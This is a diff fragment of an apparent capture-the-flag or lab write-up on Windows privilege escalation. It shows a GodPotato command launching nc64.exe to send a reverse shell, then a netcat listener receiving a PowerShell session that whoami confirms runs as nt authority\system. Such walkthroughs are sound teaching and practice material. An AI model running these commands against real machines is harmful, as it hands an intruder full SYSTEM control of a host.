@@ -509,5 +509,24 @@ PS C:\ProgramData> .\GodPotato-NET4.exe -cmd 'powershell -c C:\ProgramData\nc64.
 [*] process start with pid 6552
 ```
 
-Then ill send the connection using godpo
+Then ill send the connection using godpotato to make sure the shell runs as SYSTEM
+
+```python
+❯❯❯ rlwrap nc -lnvp 1338
+listening on [any] 1338 ...
+connect to [192.168.211.2] from (UNKNOWN) [10.0.0.5] 52052
+Windows PowerShell
+Copyright (C) Microsoft Corporation. All rights reserved.
+
+Install the latest PowerShell for new features and improvements! https://aka.ms/PSWindows
+
+PS C:\ProgramData> whoami
+whoami
+nt authority\system
+PS C:\ProgramData>
+```
+
+I now have a shell as SYSTEM
+
+
 
